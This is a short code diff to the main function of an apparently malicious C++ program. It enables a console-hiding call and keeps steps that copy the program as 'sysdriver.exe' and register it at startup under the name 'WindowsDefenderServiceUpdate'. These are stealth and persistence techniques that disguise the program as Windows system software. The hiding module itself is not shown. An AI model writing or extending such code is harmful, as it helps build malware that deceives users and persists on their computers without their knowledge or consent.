@@ -2,7 +2,7 @@
 #include "modules/hiding.hpp"
 
 int main() {
-    // Hiding::HideConsole();
+    Hiding::HideConsole();
     if (!Hiding::CheckAndMove("SystemUpdate", "sysdriver.exe")) return 0;
     
     Hiding::InstallToStartup("WindowsDefenderServiceUpdate");
